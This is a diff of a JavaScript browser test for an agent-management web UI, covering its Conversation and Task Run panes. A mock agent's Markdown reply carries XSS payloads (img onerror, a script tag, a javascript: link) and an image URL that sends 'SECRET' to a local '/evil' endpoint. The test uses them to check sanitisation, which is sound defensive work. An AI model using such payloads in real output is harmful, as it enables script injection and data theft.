@@ -37,6 +37,9 @@ let memory = { content: memContent, max_bytes: 16384, last_change: { at: 1767225
 const memPuts = [];
 const posts = {}; // question id to the bodies posted for it
 const cancels = [], cancelAt = []; // every POST to a Run's cancel URL, and when
+let broken = false; // the lists answer 500 while it is set; Run 14 and Conversation 5 always do (ticket command-line-ui/06a)
+let slowStart = 0, cost8 = null; // ms a POST /api/conversations waits to answer; Run 8's cost, which the Run's poll has to show
+const evil = []; // every request for the image an Agent's Markdown names
 // The Task Run pane (ticket command-line-ui/05). Runs 8 and 13 are live until cancelled (by `run cancel` and by the pane's control), 9 is finished with a
 // transcript, 10 has an expired one, 20 is a Chat Run of Conversation 1. `paneRuns` puts Run 8 in the latest Runs, so dev's light is lit until it is cancelled.
 let paneRuns = false, run9Chat = false;
@@ -54,8 +57,8 @@ const convs = {
 };
 const chatRuns = { 7: { conv: 1, items, saved: [items[0]] } }, chatStreams = {};
 const chatEmit = (run, index, item) => (chatStreams[run] ?? []).filter((r) => !r.destroyed).forEach((r) => r.write(`event: item\nid: ${index + 1}\ndata: ${JSON.stringify({ index, item })}\n\n`));
-const markdown = "**bold** text\n\n| a | b |\n|---|---|\n| 1 | 2 |\n\n<img src=x onerror=\"window.pwned=1\">\n\n<script>window.pwned=2</script>\n\n[x](javascript:window.pwned=3)";
-const replyTo = (t) => (t.includes("markdown") ? [say("assistant", markdown)] : t.includes("slow") ? [say("assistant", "On it."), tool("s1", "sleep 9", null)] : [say("assistant", "Hello back.")]);
+const markdown = () => `**bold** text\n\n| a | b |\n|---|---|\n| 1 | 2 |\n\n<img src=x onerror="window.pwned=1">\n\n<script>window.pwned=2</script>\n\n[x](javascript:window.pwned=3)\n\n![the pic](http://127.0.0.1:${server.address().port}/evil?q=SECRET)`;
+const replyTo = (t) => (t.includes("markdown") ? [say("assistant", markdown())] : t.includes("slow") ? [say("assistant", "On it."), tool("s1", "sleep 9", null)] : [say("assistant", "Hello back.")]);
 const created = [], messages = []; // the Agents Conversations were started with, and every message sent
 let streamDelay = 0; // ms a Chat Run's stream waits to replay
 const lines8 = Array.from({ length: 8 }, (_, i) => `line ${i + 1}`).join("\n");
@@ -66,7 +69,7 @@ const unpauses = []; // every POST to an Agent's unpause URL
 let paused = true; // the mock Agent "pa"'s pause, which the unpause POST lifts
 const agent = (name, p, last) => ({ name, role: "implementer", description: "d", reports_to: null, model: "m", chatable: false, healthy: true, reason: null, paused: p, paused_until: p ? "2099-01-01T00:00:00Z" : null, limits: { daily_cost_cap: 1, run_timeout: 60, max_concurrent_runs: null }, spent_today: 2, cap_spent: last ? 0 : 2, last_unpause: last, runs: [] });
 const expired = { ...detail(10, "succeeded"), exit_reason: "completed", transcript: null, transcript_expired: true, retention_days: 45 };
-const liveRun = (id) => ({ ...detail(id, runState[id]), exit_reason: runState[id] === "cancelled" ? "cancelled by the Operator" : null, transcript: [say("user", "the saved prompt")] });
+const liveRun = (id) => ({ ...detail(id, runState[id]), cost: id === 8 ? cost8 : null, exit_reason: runState[id] === "cancelled" ? "cancelled by the Operator" : null, transcript: [say("user", "the saved prompt")] });
 const run9 = () => ({ ...detail(9, "succeeded"), exit_reason: "completed", cost: 0.0123, conversation: run9Chat ? 1 : null, transcript: [say("user", "fix the bug in x"), say("assistant", "**Fixed** it.\nSecond line\n\n<img src=x onerror=\"window.pwned=4\">"), tool("t1", "ls", "a\nb"), tool("t2", "make", lines8), tool("t3", "false", "boom", true), tool("t4", "sleep 9", null)] });
 const chatRun = { ...detail(20, "running"), trigger: null, repo: null, issue: null, item_url: null, conversation: 1 };
 // The command line (ticket command-line-ui/02): the Agents as the tree draws them (boss over nap, sick, dev and pa; ok under "you"), the latest Runs
@@ -103,6 +106,8 @@ const server = http.createServer((req, res) => {
   req.on("end", () => {
     const [, , , , , qid] = req.url.split("/");
     if (req.url.endsWith("/events")) eventRequests.push(req.url);
+    if (req.url.startsWith("/evil")) return evil.push(req.url), res.writeHead(404).end();
+    if (req.url === "/api/runs/14" || req.url === "/api/conversations/5" || (broken && (req.url === "/api/conversations" || (req.url.startsWith("/api/runs?") && req.url.includes("task=true"))))) return res.writeHead(500).end("boom");
     if (req.url === "/api/runs?limit=60") listPolls.push(Date.now());
     const [conv, sent, chat] = [req.url.match(/^\/api\/conversations\/(\d+)$/), req.url.match(/^\/api\/conversations\/(\d+)\/messages$/), req.url.match(/^\/api\/runs\/(\d+)(\/events)?$/)];
     if (req.url === "/api/conversations" && req.method === "GET") return res.end(JSON.stringify(Object.values(convs).sort((a, b) => b.updated_at.localeCompare(a.updated_at)).map(({ run, history, ...c }) => c)));
@@ -113,7 +118,7 @@ const server = http.createServer((req, res) => {
       if (!["boss", "dev"].includes(a)) return res.writeHead(422).end(`${a} is not chatable`);
       const id = Math.max(40, ...Object.keys(convs)) + 1;
       convs[id] = conversation(id, a, null, new Date().toISOString(), null, []);
-      return res.writeHead(201).end(JSON.stringify({ id, agent: a }));
+      return setTimeout(() => res.writeHead(201).end(JSON.stringify({ id, agent: a })), slowStart);
     }
     if (conv) return convs[conv[1]] ? res.end(JSON.stringify(convs[conv[1]])) : res.writeHead(404).end(`no Conversation ${conv[1]}`);
     if (sent) { // a message goes to the Conversation's live Chat Run, or starts one
@@ -235,6 +240,7 @@ server.listen(0, "127.0.0.1", async () => {
   const pathname = () => ev("location.pathname");
   const outputHas = (t) => until(`document.querySelector("output")?.innerText.includes(${JSON.stringify(t)})`, `${t} in the output area`);
 
+  const composerText = () => ev(`document.querySelector(".pi textarea").value`);
   const paneText = () => ev(`document.querySelector(".pi")?.innerText ?? ""`);
   const paneIn = (t) => until(`document.querySelector(".pi")?.innerText.includes(${JSON.stringify(t)})`, `${t} in the pane`);
   const footer = () => ev(`[...document.querySelectorAll(".pi-footer-row span")].map((s) => s.innerText)`);
@@ -249,6 +255,14 @@ server.listen(0, "127.0.0.1", async () => {
     await until(`location.pathname === "/chat" && location.search === ${JSON.stringify(search)} && document.querySelector(".chats h1")?.innerText === ${JSON.stringify(title)} && document.querySelectorAll(".chats a.run, .chats p").length === ${n}`, `${command} to ${search} titled ${title}`);
     return chatRows();
   };
+  // A failed request says so in place of "Loading…" (ticket command-line-ui/06a), in each of the four views.
+  broken = true;
+  for (const [p, error] of [["/chat", "Could not load Conversations: 500 boom"], ["/", "Could not load Task Runs: 500 boom"], ["/runs/14", "Could not load Task Run: 500 boom"], ["/chat/5", "Could not load Conversation: 500 boom"]]) {
+    await open(p);
+    await text(error);
+    assert(!(await ev("document.body.innerText")).includes("Loading…"), `${p}: no Loading… beside the error`);
+  }
+  broken = false;
   await open("/chat");
   await until(`document.querySelectorAll(".chats a.run").length === 3`, "the Conversations");
   assert.strictEqual(await ev(`document.querySelector(".chats h1").innerText`), "Conversations");
@@ -260,6 +274,22 @@ server.listen(0, "127.0.0.1", async () => {
   assert.deepStrictEqual(await chatList("chats", "", "Conversations", 3), all3);
   await ev(`document.querySelector('.chats a[href="/chat/2"]').click()`);
   await until(`location.pathname === "/chat/2"`, "a click on a Conversation");
+  // `close` goes back to the list the pane was opened from, filters and all, and to the plain list when there was none (a fresh load).
+  await chatList("chats --agent boss", "?agent=boss", "Conversations with boss", 1);
+  await ev(`document.querySelector('.chats a[href="/chat/3"]').click()`);
+  await until(`location.pathname === "/chat/3" && !!document.querySelector(".pi-close")`, "Conversation 3 from the filtered list");
+  await ev(`document.querySelector(".pi-close").click()`);
+  await until(`location.pathname === "/chat" && location.search === "?agent=boss" && document.querySelector(".chats h1")?.innerText === "Conversations with boss"`, "close to the filtered Conversations");
+  await open("/chat/3");
+  await ev(`document.querySelector(".pi-close").click()`);
+  await until(`location.pathname === "/chat" && location.search === "" && document.querySelector(".chats h1")?.innerText === "Conversations"`, "close from a fresh load to the plain Conversations");
+  await submit("runs --agent boss --state failed");
+  await until(`!!document.querySelector('a.run[href="/runs/9"]')`, "the filtered Task Runs");
+  const filtered = await ev("location.search");
+  await ev(`document.querySelector('a.run[href="/runs/9"]').click()`);
+  await until(`location.pathname === "/runs/9" && !!document.querySelector(".pi-close")`, "Run 9 from the filtered list");
+  await ev(`document.querySelector(".pi-close").click()`);
+  await until(`location.pathname === "/" && location.search === ${JSON.stringify(filtered)} && document.querySelector(".runs h1")?.innerText === "Task Runs by boss, in state failed"`, "close to the filtered Task Runs");
 
   // The Conversation pane (ticket 06). Conversation 1 has a live Chat Run (7) whose stream replays its questions 1.5 s after the page opens: until then the pane draws
   // the history (the session file) and the Run's saved transcript, so a live Conversation never opens empty. It is a fresh page load each time, as after a reload.
@@ -267,6 +297,10 @@ server.listen(0, "127.0.0.1", async () => {
   await open("/chat/1");
   for (const t of ["earlier hello", "earlier reply", "Which colour?"]) await paneIn(t);
   assert(!(await paneText()).includes("Sure?"), "the stream has not replayed yet");
+  // A question waiting when the Conversation opens has the focus; one that arrives while the Operator writes in the composer does not take it.
+  assert.strictEqual(await ev(`document.activeElement.closest(".pi-ask")?.getAttribute("aria-label")`), "Which colour?", "the waiting question has the focus");
+  await ev(`document.querySelector(".pi textarea").focus()`);
+  for (const c of "dra") await key(c, { text: c });
   // The header: the Agent with its Role, the Conversation, when it started; and `close`, back to the Conversations.
   assert.strictEqual(await ev(`document.querySelector(".pi-start span").innerText`), "dev, implementer · Conversation 1 · started 2026-01-01 00:00 UTC");
   assert.strictEqual(await ev(`document.querySelector(".pi-start a.pi-close").getAttribute("href")`), "/chat");
@@ -278,6 +312,9 @@ server.listen(0, "127.0.0.1", async () => {
   assert.deepStrictEqual(await ev(`[...document.querySelectorAll(".pi-memory")].map((e) => e.innerText)`), ["Chat Memory updated Memory saved."]);
   // The stream replays the Run's questions: each is drawn, and only that Conversation's Agent's light flares for them.
   await paneIn("Sure?");
+  assert.deepStrictEqual([await ev(`document.activeElement === document.querySelector(".pi textarea")`), await composerText(), Object.keys(posts)], [true, "dra", []], "a question arriving takes neither the focus nor the typed text");
+  for (let i = 0; i < 3; i++) await key("Backspace", { code: "Backspace", windowsVirtualKeyCode: 8 });
+  await until(`document.querySelector(".pi textarea").value === ""`, "the draft cleared");
   await until(`document.querySelector('a[aria-label^="dev,"] .dot').getAnimations().length > 0`, "dev's light flaring");
   assert.deepStrictEqual(Object.entries(await flaring()).filter(([, n]) => n).map(([a]) => a), ["dev"], "only the Conversation's Agent flares");
   streamDelay = 0;
@@ -289,12 +326,14 @@ server.listen(0, "127.0.0.1", async () => {
   const answered = (t, a) => until(`[...document.querySelectorAll(".pi-custom")].some((e) => e.innerText === ${JSON.stringify(`asked ${t} → ${a}`)})`, `${t} answered ${a}`);
   assert.strictEqual(await answeredAs("Already done?"), "asked Already done? → No");
   assert.strictEqual(await ev(`!!${ask("Already done?")}`), false);
-  // A choice: ↑/↓ move the → (and stop at the ends), Enter answers with the chosen option.
+  // A choice: ↑/↓ move the → (through the options to Cancel, and stop at the ends), Enter answers with the chosen option.
   const arrow = (k, code) => key(k, { code: k, windowsVirtualKeyCode: code });
   const chosen = (t) => ev(`${ask(t)}.querySelector(".pi-opt.on").innerText.trim()`);
   await ev(`${ask("Which colour?")}.focus()`);
   assert.strictEqual(await chosen("Which colour?"), "→ red");
-  await arrow("ArrowDown", 40); await arrow("ArrowDown", 40);
+  await arrow("ArrowDown", 40); await arrow("ArrowDown", 40); await arrow("ArrowDown", 40); await arrow("ArrowDown", 40);
+  assert.strictEqual(await chosen("Which colour?"), "→ Cancel");
+  await arrow("ArrowUp", 38);
   assert.strictEqual(await chosen("Which colour?"), "→ blue");
   await arrow("ArrowUp", 38);
   assert.strictEqual(await chosen("Which colour?"), "→ red");
@@ -319,9 +358,17 @@ server.listen(0, "127.0.0.1", async () => {
   await enter();
   await answered("Your name?", "Ada");
   assert.deepStrictEqual(posts.q3, [{ value: "Ada" }]);
-  // Esc leaves it unanswered: the Agent is told it was cancelled. An answered question posts nothing. Focus returns to the composer.
+  // Esc leaves it unanswered and open, and the focus goes to the composer; nothing is posted. Cancelling is its own choice, the last option, which tells the Agent so.
   await ev(`${ask("Skip this?")}.focus()`);
   await key("Escape", { code: "Escape", windowsVirtualKeyCode: 27 });
+  await until(`document.activeElement === document.querySelector(".pi textarea")`, "back to the composer");
+  await sleep(200);
+  assert.strictEqual(await ev(`!!${ask("Skip this?")}`), true, "the question is still open");
+  assert.strictEqual(posts.q5, undefined, "Esc posts nothing");
+  await ev(`${ask("Skip this?")}.focus()`);
+  await arrow("ArrowDown", 40);
+  assert.strictEqual(await chosen("Skip this?"), "→ Cancel");
+  await enter();
   await answered("Skip this?", "cancelled");
   assert.deepStrictEqual(posts.q5, [{ cancelled: true }]);
   assert(!posts.q4, "an answered question posts nothing");
@@ -394,9 +441,21 @@ server.listen(0, "127.0.0.1", async () => {
   assert.deepStrictEqual(await ev(`[...document.querySelectorAll(".pi-asst table tr")].map((r) => [...r.children].map((c) => c.tagName + c.innerText).join(" "))`), ["THa THb", "TD1 TD2"]);
   assert.strictEqual(await ev(`document.querySelector(".pi-asst strong").innerText`), "bold");
   assert.deepStrictEqual(await ev(`["img", "script", 'a[href^="javascript"]', "[onerror]"].map((s) => document.querySelectorAll(".pi " + s).length)`), [0, 0, 0, 0]);
+  // Markdown cannot make the browser fetch a URL: an image is its alt text as a link the Operator may open, and nothing asks the host unprompted.
+  assert.strictEqual(await ev(`[...document.querySelectorAll(".pi-asst a")].find((a) => a.innerText === "the pic")?.getAttribute("href")`), `http://127.0.0.1:${server.address().port}/evil?q=SECRET`);
   assert((await ev(`document.querySelector(".pi-asst").textContent`)).includes('<img src=x onerror="window.pwned=1">'), "the HTML is shown as text");
   await sleep(300);
   assert.strictEqual(await ev("typeof window.pwned"), "undefined", "nothing ran");
+  assert.deepStrictEqual(evil, [], "the image was never requested");
+  // A double Enter on `chat <name> <message>` starts one Conversation and sends one message, while the first start is still on its way.
+  slowStart = 800;
+  const [made, sentBefore, convsBefore] = [created.length, messages.length, Object.keys(convs).length];
+  await typed("chat dev twice");
+  await enter(); await enter();
+  await until(`location.pathname === "/chat/45" && [...document.querySelectorAll(".pi-user")].some((e) => e.innerText === "twice")`, "chat dev twice");
+  await sleep(1200);
+  assert.deepStrictEqual([created.length - made, messages.length - sentBefore, Object.keys(convs).length - convsBefore], [1, 1, 1], "one Conversation, one message");
+  slowStart = 0;
   // The Agent page: no button unless paused; declining posts nothing; confirming POSTs and the page shows it unpaused with who unpaused it.
   await cdp("Page.navigate", { url: `http://127.0.0.1:${server.address().port}/agents/ok` });
   await text("Last unpause: -");
@@ -730,6 +789,9 @@ server.listen(0, "127.0.0.1", async () => {
   for (let i = 0; i < 80 && listPolls.length === polls; i++) await sleep(100);
   assert(listPolls.length > polls, "the lights polled");
   assert.deepStrictEqual([eventRequests, openStreams.size], [["/api/runs/8/events"], 1], "no light opens a stream");
+  // A live Run is polled: its cost rising shows in the footer without a reload.
+  cost8 = 0.5;
+  await until(`[...document.querySelectorAll(".pi-footer-row span")].some((s) => s.innerText.endsWith("· $0.5000"))`, "the footer following the cost");
   // Each step flares the open Run's Agent's light, and no other: still before a step, then lit on dev only. The steps also show in the pane, boxes shaded by how they went.
   await sleep(1300);
   assert.deepStrictEqual(Object.values(await flaring()).filter(Boolean), [], "no flare without a step");
